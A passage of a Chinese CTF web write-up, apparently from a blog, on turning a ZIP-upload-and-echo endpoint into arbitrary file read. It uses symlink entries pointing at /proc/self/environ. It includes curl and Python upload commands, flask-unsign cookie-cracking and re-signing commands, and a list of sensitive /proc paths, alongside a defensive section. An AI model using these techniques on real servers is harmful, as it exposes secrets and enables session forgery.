+<p>能读任意文件之后，问题变成“读哪个”。</p>
+<p>这次放了三个目标：</p>
+<table>
+<thead>
+<tr>
+<th>文件名</th>
+<th>链接目标</th>
+<th>用途</th>
+</tr>
+</thead>
+<tbody><tr>
+<td><code>mac</code></td>
+<td><code>/sys/class/net/eth0/address</code></td>
+<td>验证软链是否生效，输出是一串 MAC 地址，安全、无副作用</td>
+</tr>
+<tr>
+<td><code>cmdline</code></td>
+<td><code>/proc/self/cmdline</code></td>
+<td>看进程启动命令，确认 <code>uwsgi</code>、应用路径、配置</td>
+</tr>
+<tr>
+<td><code>environ</code></td>
+<td><code>/proc/self/environ</code></td>
+<td>看环境变量，flag 通常在里面</td>
+</tr>
+</tbody></table>
+<h3 id="sys-class-net-eth0-address"><a href="#sys-class-net-eth0-address" class="headerlink" title="/sys/class/net/eth0/address"></a><code>/sys/class/net/eth0/address</code></h3><p>这是网卡的 MAC 地址，只读、无害。如果回显里出现类似 <code>02:42:ac:11:00:02</code> 的字符串，说明：</p>
+<ol>
+<li>服务端确实把 ZIP 条目还原成了符号链接；</li>
+<li>应用读取时确实跟随了链接；</li>
+<li>我们可以继续读别的文件。</li>
+</ol>
+<p>它相当于一个“探针”，先确认漏洞成立，再去碰敏感文件。</p>
+<h3 id="proc-self-cmdline"><a href="#proc-self-cmdline" class="headerlink" title="/proc/self/cmdline"></a><code>/proc/self/cmdline</code></h3><p><code>/proc</code> 是内核暴露给用户态的窗口，每个进程一个目录：</p>
+<figure class="highlight text"><table><tr><td class="code"><pre><span class="line">/proc/&lt;pid&gt;/</span><br></pre></td></tr></table></figure>
+
+<p><code>/proc/self</code> 是一个魔法链接，指向<strong>当前正在解析这个路径的进程</strong>。<code>cmdline</code> 是启动命令行，用 <code>\0</code> 分隔：</p>
+<figure class="highlight text"><table><tr><td class="code"><pre><span class="line">uwsgi\0--ini\0app.ini\0</span><br></pre></td></tr></table></figure>
+
+<p>它能告诉我们：应用服务器是什么、配置文件在哪、工作目录大概在哪。</p>
+<h3 id="proc-self-environ"><a href="#proc-self-environ" class="headerlink" title="/proc/self/environ"></a><code>/proc/self/environ</code></h3><p><code>environ</code> 是进程的环境变量，同样是 <code>\0</code> 分隔的 <code>KEY=VALUE</code>：</p>
+<figure class="highlight text"><table><tr><td class="code"><pre><span class="line">PATH=/usr/local/bin:...\0FLAG=CTF2&#123;...&#125;\0...</span><br></pre></td></tr></table></figure>
+
+<p>flag 如果是在启动时通过环境变量注入的，这里就能直接看到。</p>
+<p>其他常用的 <code>/proc/self/*</code>：</p>
+<table>
+<thead>
+<tr>
+<th>路径</th>
+<th>内容</th>
+</tr>
+</thead>
+<tbody><tr>
+<td><code>cwd</code></td>
+<td>进程工作目录（软链）</td>
+</tr>
+<tr>
+<td><code>exe</code></td>
+<td>可执行文件（软链）</td>
+</tr>
+<tr>
+<td><code>root</code></td>
+<td>进程根目录（软链）</td>
+</tr>
+<tr>
+<td><code>maps</code></td>
+<td>内存映射，能看到加载了哪些库、路径</td>
+</tr>
+<tr>
+<td><code>mountinfo</code></td>
+<td>挂载信息</td>
+</tr>
+<tr>
+<td><code>status</code></td>
+<td>进程状态、UID、GID</td>
+</tr>
+<tr>
+<td><code>fd/</code></td>
+<td>打开的文件描述符</td>
+</tr>
+<tr>
+<td><code>net/</code></td>
+<td>该进程网络命名空间下的网络信息</td>
+</tr>
+</tbody></table>
+<details class="note nx-note think">
+<summary><p><strong>思考 09｜为什么先读 <code>/sys/class/net/eth0/address</code>，不直接读 <code>environ</code>？</strong></p>
+</summary>
+<div class="nx-note__body"><p>两个原因：</p>
+<ol>
+<li><strong>验证链路</strong>：MAC 地址是一眼能认出来的格式，读到它就说明软链和读取都成立；读不到也能尽早发现“解压器不还原软链”或“eth0 不存在”；</li>
+<li><strong>降低副作用</strong>：MAC 是只读的公开信息，不会触发告警，也不会像读 <code>/etc/shadow</code> 那样直接失败。</li>
+</ol>
+<p>打任意文件读取时，先用一个“确定存在、内容可识别、无敏感副作用”的文件做探针，是很实用的习惯。</p>
+</div>
+</details>
+
+<details class="note nx-note think">
+<summary><p><strong>思考 10｜<code>/proc/self</code> 里的 <code>self</code> 到底是谁？</strong></p>
+</summary>
+<div class="nx-note__body"><p>是<strong>打开这个路径的那个进程</strong>。</p>
+<ul>
+<li>如果 Flask 应用用 <code>open()</code> 读文件，<code>self</code> 就是 uWSGI 的 worker；</li>
+<li>如果应用用 <code>os.popen(&quot;cat ...&quot;)</code> 读，<code>self</code> 就是 <code>cat</code> 进程；</li>
+<li>不管是谁，它都是 uWSGI 的后代，环境变量从 master 一路继承下来。</li>
+</ul>
+<p>所以 <code>/proc/self/environ</code> 读到的不是“服务器的全局环境”，而是“当前读文件这个进程的环境”。这也解释了为什么 flag 在环境变量里时，换哪个子进程读都能读到。</p>
+</div>
+</details>
+
+<h2 id="为什么-environ-里有-flag：uWSGI-的进程模型"><a href="#为什么-environ-里有-flag：uWSGI-的进程模型" class="headerlink" title="为什么 environ 里有 flag：uWSGI 的进程模型"></a>为什么 environ 里有 flag：uWSGI 的进程模型</h2><p class="kp-index"><span class="kp-index__no">07</span><span class="kp-index__name">uWSGI 环境变量</span><span class="kp-index__lv">Lv.4</span></p>
+
+<p>再回到架构图：</p>
+<figure class="highlight text"><table><tr><td class="code"><pre><span class="line">用户浏览器</span><br><span class="line">   ↓</span><br><span class="line">Nginx / openresty        反向代理</span><br><span class="line">   ↓</span><br><span class="line">uWSGI                    应用服务器，管理 worker</span><br><span class="line">   ↓</span><br><span class="line">Flask Application        执行 Python 业务逻辑</span><br></pre></td></tr></table></figure>
+
+<p>uWSGI 启动时通常是这样的：</p>
+<figure class="highlight bash"><table><tr><td class="code"><pre><span class="line">uwsgi --ini app.ini</span><br></pre></td></tr></table></figure>
+
+<p>master 进程读取配置、绑定端口，然后 <code>fork()</code> 出一批 worker。请求真正由 worker 里的 Flask 应用处理。</p>
+<p>如果部署时 flag 是通过环境变量注入的，比如：</p>
+<figure class="highlight bash"><table><tr><td class="code"><pre><span class="line"><span class="built_in">export</span> FLAG=<span class="string">&#x27;CTF2&#123;...&#125;&#x27;</span></span><br><span class="line">uwsgi --ini app.ini</span><br></pre></td></tr></table></figure>
+
+<p>那么进程树大概是这样：</p>
+<figure class="highlight text"><table><tr><td class="code"><pre><span class="line">PID 1000: uwsgi master        environ 里有 FLAG</span><br><span class="line">    |</span><br><span class="line">    | fork()</span><br><span class="line">    |</span><br><span class="line">    +---- PID 1001: uwsgi worker     继承 FLAG</span><br><span class="line">                 |</span><br><span class="line">                 | os.popen(&quot;cat ...&quot;)</span><br><span class="line">                 |</span><br><span class="line">                 +---- PID 1002: sh   继承 FLAG</span><br><span class="line">                            |</span><br><span class="line">                            +---- PID 1003: cat   继承 FLAG</span><br></pre></td></tr></table></figure>
+
+<p>Linux 里，<code>fork()</code> 创建的子进程会<strong>继承父进程的环境变量</strong>；<code>execve()</code> 执行新程序时，如果没有显式替换环境，也会继续传下去。所以从 master 到 worker、再到 <code>sh</code>、<code>cat</code>，<code>FLAG</code> 一直在环境里。</p>
+<p>我们的软链指向 <code>/proc/self/environ</code>，无论最终是谁打开它，读到的环境里都有 <code>FLAG</code>。</p>
+<p>另一种常见写法是在 uWSGI 配置里加：</p>
+<figure class="highlight ini"><table><tr><td class="code"><pre><span class="line"><span class="attr">env</span> = FLAG=CTF2&#123;...&#125;</span><br></pre></td></tr></table></figure>
+
+<p>uWSGI 会把这类变量设置到应用进程的环境里；具体是否出现在 <code>/proc/self/environ</code>，取决于它是启动前 <code>export</code> 还是在进程内 <code>setenv</code>。<strong>最稳的情况还是启动前 export</strong>，初始环境块里一定有。</p>
+<details class="note nx-note think">
+<summary><p><strong>思考 11｜为什么 flag 放在环境变量里，比放在文件里更危险？</strong></p>
+</summary>
+<div class="nx-note__body"><p>因为环境变量会被<strong>所有后代进程继承</strong>。</p>
+<ul>
+<li>只要有一个任意文件读取，读 <code>/proc/self/environ</code> 就能拿到；</li>
+<li>进程崩溃、打日志、上报监控时，环境变量可能被一起带出去；</li>
+<li>子进程（<code>sh</code>、<code>cat</code>、<code>curl</code>）都带着它，攻击面比一个文件大得多。</li>
+</ul>
+<p>相对地，flag 放在一个权限 600 的文件里，至少还要求读取进程有对应权限、路径也得对。环境变量则是“每个子进程都随身携带的一份副本”。</p>
+<p>所以生产环境里，密钥、flag、数据库密码这类东西，能放密钥管理服务就别放环境变量。</p>
+</div>
+</details>
+
+<details class="note nx-note think">
+<summary><p><strong>思考 12｜如果 <code>environ</code> 里没有 FLAG，接下来读什么？</strong></p>
+</summary>
+<div class="nx-note__body"><p>按信息量从高到低试：</p>
+<ol>
+<li><code>/proc/self/cmdline</code> + <code>/proc/self/cwd</code>：确认应用路径和工作目录，去找源码；</li>
+<li>应用源码：flag 可能是从某个文件读的，路径就写在代码里；</li>
+<li><code>/flag</code>、<code>/app/flag</code>、<code>/home/*/flag</code> 这类常见路径；</li>
+<li><code>/proc/1/environ</code>：主进程的环境，有时 flag 只在 master 里；</li>
+<li><code>/proc/self/mountinfo</code>：看有没有挂载进来的 secret 卷。</li>
+</ol>
+<p>任意文件读取的价值不只是“读 flag”，更是“读配置、读源码、读进程信息”，然后顺着线索找 flag。</p>
+</div>
+</details>
+
+<h2 id="上传、解压，从二进制回显里捞出-flag"><a href="#上传、解压，从二进制回显里捞出-flag" class="headerlink" title="上传、解压，从二进制回显里捞出 flag"></a>上传、解压，从二进制回显里捞出 flag</h2><p class="kp-index"><span class="kp-index__no">08</span><span class="kp-index__name">任意文件读取</span><span class="kp-index__lv">Lv.4</span></p>
+
+<p>Zip 构造好之后，用 <code>curl</code> 上传。表单字段名从页面上看不出来，抓包或者试一下就知道是 <code>the_file</code>：</p>
+<figure class="highlight bash"><table><tr><td class="code"><pre><span class="line">curl -s --output - \</span><br><span class="line">  -F <span class="string">&quot;the_file=@rd.zip&quot;</span> \</span><br><span class="line">  <span class="string">&quot;http://cd81df9ed1dcfe6a0394966e.http-ctf2.dasctf.com/upload&quot;</span> \</span><br><span class="line">  | strings | grep -a FLAG</span><br></pre></td></tr></table></figure>
+
+<p>结果：</p>
+<p><img src="/2026/12/02/web-ctf-babypython/07-flag.png" alt="拿到 flag"></p>
+<p><em>图 7：<code>FLAG=CTF2&#123;0e56a421-ea35-41d1-838c-a0e431a41bdb&#125;</code></em></p>
+<p>几个参数解释一下：</p>
+<table>
+<thead>
+<tr>
+<th>参数</th>
+<th>作用</th>
+</tr>
+</thead>
+<tbody><tr>
+<td><code>-s</code></td>
+<td>静默模式，不打印进度条</td>
+</tr>
+<tr>
+<td><code>--output -</code></td>
+<td>把响应体写到 stdout（等价于 <code>-o -</code>）</td>
+</tr>
+<tr>
+<td><code>-F &quot;the_file=@rd.zip&quot;</code></td>
+<td>multipart 上传，字段名 <code>the_file</code>，<code>@</code> 表示读本地文件</td>
+</tr>
+<tr>
+<td><code>strings</code></td>
+<td>从二进制里提取可打印字符串</td>
+</tr>
+<tr>
+<td><code>grep -a</code></td>
+<td>把输入当文本处理，避免 <code>Binary file matches</code></td>
+</tr>
+</tbody></table>
+<p>为什么要 <code>strings</code>？因为 <code>/proc/self/cmdline</code> 和 <code>/proc/self/environ</code> 都是 <code>\0</code> 分隔的：</p>
+<figure class="highlight text"><table><tr><td class="code"><pre><span class="line">uwsgi\0--ini\0app.ini\0PATH=/...\0FLAG=CTF2&#123;...&#125;\0</span><br></pre></td></tr></table></figure>
+
+<p>HTTP 响应里带着这些 <code>\0</code>，直接看是一堆乱码。<code>strings</code> 会把连续的可见字符切成一行一行，<code>FLAG=...</code> 就露出来了。</p>
+<p>不用 <code>strings</code> 也行，把 <code>\0</code> 换成换行：</p>
+<figure class="highlight bash"><table><tr><td class="code"><pre><span class="line">curl -s --output - -F <span class="string">&quot;the_file=@rd.zip&quot;</span> <span class="string">&quot;http://.../upload&quot;</span> \</span><br><span class="line">  | <span class="built_in">tr</span> <span class="string">&#x27;\0&#x27;</span> <span class="string">&#x27;\n&#x27;</span> | grep FLAG</span><br></pre></td></tr></table></figure>
+
+<p>或者用 Python 收原始字节再正则：</p>
+<figure class="highlight python"><table><tr><td class="code"><pre><span class="line"><span class="keyword">import</span> re, requests</span><br><span class="line">r = requests.post(<span class="string">&quot;http://.../upload&quot;</span>, files=&#123;<span class="string">&quot;the_file&quot;</span>: <span class="built_in">open</span>(<span class="string">&quot;rd.zip&quot;</span>, <span class="string">&quot;rb&quot;</span>)&#125;)</span><br><span class="line"><span class="built_in">print</span>(re.search(<span class="string">rb&quot;FLAG=CTF2\&#123;[^&#125;]*\&#125;&quot;</span>, r.content).group().decode())</span><br></pre></td></tr></table></figure>
+
+<details class="note nx-note think">
+<summary><p><strong>思考 13｜为什么 <code>grep FLAG</code> 有时只输出 <code>Binary file (standard input) matches</code>？</strong></p>
+</summary>
+<div class="nx-note__body"><p>GNU grep 会检测输入里有没有 <code>\0</code>。一旦认为是二进制，它默认不打印匹配行，只告诉你“匹配到了”。</p>
+<p><code>grep -a</code>（<code>--text</code>）强制把输入当文本，逐行匹配并输出。<code>strings</code> 已经先把 <code>\0</code> 去掉了，但管道里可能还有别的控制字符，所以 <code>grep -a</code> 更稳。</p>
+<p>同类参数还有 <code>grep -I</code>（忽略二进制），但那是“跳过”，不是“当文本读”，别用错。</p>
+</div>
+</details>
+
+<h2 id="知识点补充"><a href="#知识点补充" class="headerlink" title="知识点补充"></a>知识点补充</h2><h3 id="1-ZIP-里的-external-attr-到底在哪"><a href="#1-ZIP-里的-external-attr-到底在哪" class="headerlink" title="1. ZIP 里的 external_attr 到底在哪"></a>1. ZIP 里的 <code>external_attr</code> 到底在哪</h3><p>ZIP 文件有两个目录结构：</p>
+<table>
+<thead>
+<tr>
+<th>结构</th>
+<th>作用</th>
+</tr>
+</thead>
+<tbody><tr>
+<td>Local file header</td>
+<td>每个条目开头，记录文件名、压缩方式、数据</td>
+</tr>
+<tr>
+<td>Central directory</td>
+<td>文件末尾，记录所有条目的元数据，解压器主要看这里</td>
+</tr>
+</tbody></table>
+<p><code>external_attr</code> 在 central directory 的条目里，32 位：</p>
+<figure class="highlight text"><table><tr><td class="code"><pre><span class="line">高 16 位：Unix 文件模式（类型 + 权限）</span><br><span class="line">低 16 位：DOS 属性</span><br></pre></td></tr></table></figure>
+
+<p>配合 “version made by” 的高字节（<code>create_system</code>），解压器才知道这 16 位该怎么解释。<code>unzip -v rd.zip</code> 或 <code>zipinfo -v rd.zip</code> 能看到类似这样的信息：</p>
+<figure class="highlight text"><table><tr><td class="code"><pre><span class="line">apparent file type:                  binary</span><br><span class="line">Unix file attributes (120777 octal): lrwxrwxrwx</span><br><span class="line">MS-DOS file attributes (00 hex):     none</span><br></pre></td></tr></table></figure>
+
+<p><code>120777</code> 里的 <code>12</code> 就是 <code>S_IFLNK</code>，后面的 <code>0777</code> 是权限；<code>lrwxrwxrwx</code> 的第一个字符 <code>l</code> 就是 link。看到这一行，说明条目已经被正确标成符号链接。</p>
+<h3 id="2-符号链接、硬链接与-open"><a href="#2-符号链接、硬链接与-open" class="headerlink" title="2. 符号链接、硬链接与 open"></a>2. 符号链接、硬链接与 <code>open</code></h3><table>
+<thead>
+<tr>
+<th>类型</th>
+<th>本质</th>
+<th>跨文件系统</th>
+<th>删除目标后</th>
+</tr>
+</thead>
+<tbody><tr>
+<td>符号链接</td>
+<td>一个存着目标路径的特殊文件</td>
+<td>可以</td>
+<td>变成悬空链接</td>
+</tr>
+<tr>
+<td>硬链接</td>
+<td>指向同一个 inode 的另一个目录项</td>
+<td>不可以</td>
+<td>另一个名字仍可访问</td>
+</tr>
+</tbody></table>
+<p><code>open()</code> 默认跟随符号链接；不想跟随要用 <code>O_NOFOLLOW</code>。应用做“解压后读取”时，如果没检查 <code>lstat</code> &#x2F; 没限制路径，就会顺着链接读到解压目录之外。</p>
+<h3 id="3-Python-zipfile-vs-unzip"><a href="#3-Python-zipfile-vs-unzip" class="headerlink" title="3. Python zipfile vs unzip"></a>3. Python <code>zipfile</code> vs <code>unzip</code></h3><table>
+<thead>
+<tr>
+<th>工具</th>
+<th>是否还原软链</th>
+<th>说明</th>
+</tr>
+</thead>
+<tbody><tr>
+<td>Info-ZIP <code>unzip</code></td>
+<td>是</td>
+<td>按 Unix 模式位还原，<code>symlink()</code></td>
+</tr>
+<tr>
+<td>Python <code>zipfile</code></td>
+<td>否</td>
+<td>一律当普通文件写，内容是目标路径</td>
+</tr>
+<tr>
+<td><code>bsdtar</code> &#x2F; <code>7z</code></td>
+<td>视版本和参数</td>
+<td>有的默认还原，有的需要开关</td>
+</tr>
+</tbody></table>
+<p>这也是复现时最容易翻车的地方：payload 没问题，本地用 Python 解压看到的是路径字符串，就以为打不通。<strong>先确认服务端的解压方式。</strong></p>
+<h3 id="4-proc-文件系统速查"><a href="#4-proc-文件系统速查" class="headerlink" title="4. /proc 文件系统速查"></a>4. <code>/proc</code> 文件系统速查</h3><table>
+<thead>
+<tr>
+<th>路径</th>
+<th>内容</th>
+<th>备注</th>
+</tr>
+</thead>
+<tbody><tr>
+<td><code>/proc/self</code></td>
+<td>当前进程的魔法链接</td>
+<td>谁打开就指向谁</td>
+</tr>
+<tr>
+<td><code>/proc/self/cmdline</code></td>
+<td>启动命令行</td>
+<td><code>\0</code> 分隔</td>
+</tr>
+<tr>
+<td><code>/proc/self/environ</code></td>
+<td>环境变量</td>
+<td><code>\0</code> 分隔，初始环境</td>
+</tr>
+<tr>
+<td><code>/proc/self/cwd</code></td>
+<td>工作目录</td>
+<td>软链</td>
+</tr>
+<tr>
+<td><code>/proc/self/exe</code></td>
+<td>可执行文件</td>
+<td>软链</td>
+</tr>
+<tr>
+<td><code>/proc/self/root</code></td>
+<td>进程根目录</td>
+<td>软链，容器里很有用</td>
+</tr>
+<tr>
+<td><code>/proc/self/maps</code></td>
+<td>内存映射</td>
+<td>看加载的库和路径</td>
+</tr>
+<tr>
+<td><code>/proc/self/fd/</code></td>
+<td>文件描述符</td>
+<td>可能读到已打开的日志、配置</td>
+</tr>
+<tr>
+<td><code>/proc/1/environ</code></td>
+<td>PID 1 的环境</td>
+<td>容器里的主进程</td>
+</tr>
+</tbody></table>
+<p>注意：<code>/proc/self/environ</code> 反映的是进程启动时的初始环境块；进程运行中通过 <code>setenv()</code> 新加的变量不一定出现在这里。flag 如果是启动前 <code>export</code> 的，最稳。</p>
+<h3 id="5-uWSGI-Nginx-Flask-的分工"><a href="#5-uWSGI-Nginx-Flask-的分工" class="headerlink" title="5. uWSGI &#x2F; Nginx &#x2F; Flask 的分工"></a>5. uWSGI &#x2F; Nginx &#x2F; Flask 的分工</h3><table>
+<thead>
+<tr>
+<th>层</th>
+<th>角色</th>
+<th>和本题的关系</th>
+</tr>
+</thead>
+<tbody><tr>
+<td>Nginx &#x2F; openresty</td>
+<td>反向代理、静态资源、TLS</td>
+<td><code>Server: openresty</code> 的来源</td>
+</tr>
+<tr>
+<td>uWSGI</td>
+<td>应用服务器，管理 worker 进程</td>
+<td>进程树的上游，环境变量的源头</td>
+</tr>
+<tr>
+<td>Flask</td>
+<td>业务逻辑</td>
+<td>处理 <code>/upload</code>，解压、读文件、回显</td>
+</tr>
+</tbody></table>
+<p>uWSGI 的 worker 是 master <code>fork()</code> 出来的，环境变量一路继承。即使应用再 <code>popen()</code> 出 <code>sh</code>、<code>cat</code>，环境也还在。</p>
+<h3 id="6-Flask-session-与-flask-unsign"><a href="#6-Flask-session-与-flask-unsign" class="headerlink" title="6. Flask session 与 flask-unsign"></a>6. Flask session 与 flask-unsign</h3><figure class="highlight text"><table><tr><td class="code"><pre><span class="line">session = base64url(payload) + &quot;.&quot; + timestamp + &quot;.&quot; + HMAC</span><br></pre></td></tr></table></figure>
+
+<table>
+<thead>
+<tr>
+<th>操作</th>
+<th>命令</th>
+<th>需要 key</th>
+</tr>
+</thead>
+<tbody><tr>
+<td>解码</td>
+<td><code>flask-unsign --decode --cookie ...</code></td>
+<td>不需要</td>
+</tr>
+<tr>
+<td>爆破签名</td>
+<td><code>flask-unsign --unsign --cookie ... --wordlist ...</code></td>
+<td>需要字典，不需要预先知道 key</td>
+</tr>
+<tr>
+<td>重新签名</td>
+<td><code>flask-unsign --sign --cookie &quot;&#123;&#39;username&#39;:&#39;admin&#39;&#125;&quot; --secret ...</code></td>
+<td>需要 key</td>
+</tr>
+</tbody></table>
+<p>session 是<strong>签名</strong>不是加密，所以 payload 永远可读；安全性完全依赖 <code>SECRET_KEY</code> 不泄露。</p>
+<h3 id="7-二进制回显的几种处理方式"><a href="#7-二进制回显的几种处理方式" class="headerlink" title="7. 二进制回显的几种处理方式"></a>7. 二进制回显的几种处理方式</h3><table>
+<thead>
+<tr>
+<th>方式</th>
+<th>命令</th>
+<th>适合</th>
+</tr>
+</thead>
+<tbody><tr>
+<td>提取字符串</td>
+<td><code>strings</code></td>
+<td>快速看 <code>KEY=VALUE</code></td>
+</tr>
+<tr>
+<td>换行替换</td>
+<td><code>tr &#39;\0&#39; &#39;\n&#39;</code></td>
+<td>保留完整内容</td>
+</tr>
+<tr>
+<td>十六进制</td>
+<td><code>xxd</code> &#x2F; <code>hexdump -C</code></td>
+<td>精确定位字节</td>
+</tr>
+<tr>
+<td>正则</td>
+<td>Python <code>re.search(rb&quot;...&quot;)</code></td>
+<td>脚本化、批量</td>
+</tr>
+</tbody></table>
+<h2 id="几个容易踩的坑"><a href="#几个容易踩的坑" class="headerlink" title="几个容易踩的坑"></a>几个容易踩的坑</h2><table>
+<thead>
+<tr>
+<th>#</th>
+<th>坑</th>
+<th>现象</th>
+<th>正确做法</th>
+</tr>
+</thead>
+<tbody><tr>
+<td>1</td>
+<td>传普通文件</td>
+<td>被“只收 Zip”拦下</td>
+<td>先打一个正常 Zip 看回显</td>
+</tr>
+<tr>
+<td>2</td>
+<td>Zip 里放普通文件</td>
+<td>只能回显自己写的内容</td>
+<td>需要构造 <code>S_IFLNK</code> 条目</td>
+</tr>
+<tr>
+<td>3</td>
+<td>忘记 <code>create_system = 3</code></td>
+<td>解压成普通文件，回显路径字符串</td>
+<td>声明 Unix 语义</td>
+</tr>
+<tr>
+<td>4</td>
+<td>忘记 <code>&lt;&lt; 16</code></td>
+<td>模式位跑到低 16 位，软链不生效</td>
+<td><code>external_attr</code> 高 16 位放 Unix 模式</td>
+</tr>
+<tr>
+<td>5</td>
+<td>用 Python <code>zipfile</code> 本地复现</td>
+<td>看到的是 <code>/proc/self/environ</code> 这行字</td>
+<td>用 <code>unzip</code> &#x2F; <code>bsdtar</code> 验证</td>
+</tr>
+<tr>
+<td>6</td>
+<td>目标文件不存在</td>
+<td><code>unzip</code> 报 <code>symlink error</code> 或跳过</td>
+<td>先用确定存在的文件做探针</td>
+</tr>
+<tr>
+<td>7</td>
+<td><code>/sys/class/net/eth0</code> 不存在</td>
+<td>读不到 MAC</td>
+<td>用 <code>/proc/net/dev</code> 看接口名，或换目标</td>
+</tr>
+<tr>
+<td>8</td>
+<td>直接用 <code>grep FLAG</code></td>
+<td>只提示 <code>Binary file matches</code></td>
+<td><code>grep -a</code> 或先 <code>strings</code></td>
+</tr>
+<tr>
+<td>9</td>
+<td>表单字段名写错</td>
+<td>上传失败 &#x2F; 400</td>
+<td>抓包确认 <code>the_file</code></td>
+</tr>
+<tr>
+<td>10</td>
+<td>忘记 <code>--output -</code></td>
+<td>二进制刷屏，终端乱码</td>
+<td>输出到 stdout 再接管道</td>
+</tr>
+<tr>
+<td>11</td>
+<td>把 session 解码当成伪造</td>
+<td>改了 Cookie 还是 guest</td>
+<td>解码不需要 key，签名才需要</td>
+</tr>
+<tr>
+<td>12</td>
+<td>只盯着 <code>environ</code></td>
+<td>读不到就放弃</td>
+<td>读 <code>cmdline</code> &#x2F; <code>cwd</code> &#x2F; 源码，顺线索找 flag</td>
+</tr>
+</tbody></table>
+<h2 id="完整流程速查"><a href="#完整流程速查" class="headerlink" title="完整流程速查"></a>完整流程速查</h2><table>
+<thead>
+<tr>
+<th>步骤</th>
+<th>目的</th>
+<th>操作</th>
+<th>结果</th>
+</tr>
+</thead>
+<tbody><tr>
+<td>1</td>
+<td>找入口</td>
+<td>打开页面，看上传框</td>
+<td><code>/upload</code>，只收 Zip</td>
+</tr>
+<tr>
+<td>2</td>
+<td>看行为</td>
+<td>传一个正常 Zip</td>
+<td>解压并回显内容</td>
+</tr>
+<tr>
+<td>3</td>
+<td>认技术栈</td>
+<td>看响应头、Cookie</td>
+<td>openresty + Flask</td>
+</tr>
+<tr>
+<td>4</td>
+<td>解码 session</td>
+<td><code>flask-unsign --decode</code></td>
+<td><code>&#123;&#39;username&#39;: &#39;guest&#39;&#125;</code></td>
+</tr>
+<tr>
+<td>5</td>
+<td>想利用</td>
+<td>解压 + 读取 + 回显</td>
+<td>符号链接 → 任意文件读取</td>
+</tr>
+<tr>
+<td>6</td>
+<td>造 Zip</td>
+<td><code>create_system=3</code> + <code>S_IFLNK&lt;&lt;16</code></td>
+<td>三个软链条目</td>
+</tr>
+<tr>
+<td>7</td>
+<td>上传</td>
+<td><code>curl -F the_file=@rd.zip</code></td>
+<td>回显二进制内容</td>
+</tr>
+<tr>
+<td>8</td>
+<td>取 flag</td>
+<td><code>strings | grep -a FLAG</code></td>
+<td><code>FLAG=CTF2&#123;...&#125;</code></td>
+</tr>
+</tbody></table>
+<h2 id="顺手聊聊怎么防"><a href="#顺手聊聊怎么防" class="headerlink" title="顺手聊聊怎么防"></a>顺手聊聊怎么防</h2><p>这道题的防线几乎每一层都缺了一块：</p>
+<table>
+<thead>
+<tr>
+<th>优先级</th>
+<th>措施</th>
+<th>说明</th>
+</tr>
+</thead>
+<tbody><tr>
+<td>★★★</td>
+<td><strong>解压时禁止符号链接</strong></td>
+<td>解析条目时检查 <code>S_IFLNK</code>，直接跳过；或解压后 <code>lstat</code> 校验</td>
+</tr>
+<tr>
+<td>★★★</td>
+<td><strong>解析后的真实路径必须在解压目录内</strong></td>
+<td><code>realpath()</code> 后判断前缀，防软链 + 路径穿越</td>
+</tr>
+<tr>
+<td>★★★</td>
+<td><strong>不要把秘密放环境变量</strong></td>
+<td>用密钥管理服务 &#x2F; 受限文件，减少 <code>/proc/self/environ</code> 的价值</td>
+</tr>
+<tr>
+<td>★★☆</td>
+<td><strong>上传目录不可执行、不可被应用直接读取</strong></td>
+<td>与 Web 根目录、模板目录隔离</td>
+</tr>
+<tr>
+<td>★★☆</td>
+<td><strong>不要回显解压内容</strong></td>
+<td>只返回成功&#x2F;失败，别把文件内容拼进响应</td>
+</tr>
+<tr>
+<td>★★☆</td>
+<td><strong>最小权限运行</strong></td>
+<td>Web 用户读不到 <code>/flag</code>、<code>/proc/1/environ</code> 等</td>
+</tr>
+<tr>
+<td>★☆☆</td>
+<td><strong>限制上传类型与大小</strong></td>
+<td>只能提高门槛，不能替代解压侧校验</td>
+</tr>
+</tbody></table>
+<p>核心原则：<strong>解压出来的东西是不可信的。</strong> 不只检查文件名，还要检查文件类型、真实路径、是否软链。只要应用把“解压目录里的文件名”当成“自己目录里的普通文件”来读，符号链接就会把它带到任何地方。</p>
+<h2 id="小结"><a href="#小结" class="headerlink" title="小结"></a>小结</h2><p>这道题把一条很完整的链串了起来：</p>
+<ul>
+<li><strong>入口</strong>：只收 Zip 的上传口，解压后回显文件内容；</li>
+<li><strong>指纹</strong>：<code>Server: openresty</code> + Flask session，推断出 Nginx → uWSGI → Flask；</li>
+<li><strong>诱饵</strong>：页面让你先成为 admin，但 session 只是签名，解码容易、伪造难；</li>
+<li><strong>核心</strong>：ZIP 条目可以记录 <code>S_IFLNK</code>，<code>unzip</code> 会把它还原成真正的符号链接；</li>
+<li><strong>读取</strong>：应用读文件时跟随软链，<code>/proc/self/environ</code> 直接暴露环境变量；</li>
+<li><strong>拿 flag</strong>：uWSGI worker 继承了启动时的 <code>FLAG</code>，<code>strings | grep -a</code> 从二进制回显里捞出来。</li>
+</ul>
+<p>真正容易卡住的，往往不是“怎么造 Zip”，而是两个认知：</p>
+<ol>
+<li><strong>解压器决定 payload 成不成立</strong>：<code>unzip</code> 还原软链，Python <code>zipfile</code> 不还原，打之前先确认；</li>
+<li><strong><code>/proc/self</code> 是动态的</strong>：<code>self</code> 指向当前读文件的进程，环境变量沿着进程树继承，所以 flag 在谁的环境里都能被读到。</li>
+</ol>
+<p>最后留三个问题，你可以自己想一想：</p>
+<ol>
+<li>如果服务端用 Python <code>zipfile</code> 解压，但解压后会把文件复制到另一个目录再读，你还能怎么利用这个上传口？</li>
+<li>如果 <code>/proc/self/environ</code> 被 <code>hidepid</code> 或权限挡住，<code>/proc/self/cmdline</code>、<code>cwd</code>、<code>maps</code> 里哪些信息还能帮你找到 flag？</li>
+<li>如果 flag 不在环境变量里，而在应用启动时读进内存的配置对象里，你还能从哪些 <code>/proc</code> 文件或应用文件里把它挖出来？</li>
+</ol>
+<p>下一步可以练：Zip Slip（条目名路径穿越覆盖文件）、Python <code>zipfile</code> 的安全解压（自己实现 <code>os.symlink</code> 校验）、以及从 <code>/proc/self/maps</code> + <code>/proc/self/fd</code> 里找已打开文件的技巧。</p>
+]]></content>
+      <categories>
+        <category>CTF</category>
+        <category>Web</category>
+        <category>文件上传</category>
+      </categories>
+      <tags>
+        <tag>任意文件读取</tag>
+        <tag>文件上传</tag>
+        <tag>ZIP 符号链接</tag>
+        <tag>/proc</tag>
+        <tag>环境变量泄露</tag>
+        <tag>Flask</tag>
+        <tag>uWSGI</tag>
+        <tag>openresty</tag>
+        <tag>flask-unsign</tag>
+        <tag>Python</tag>
+        <tag>国赛</tag>
+      </tags>
+  </entry>
 </search>
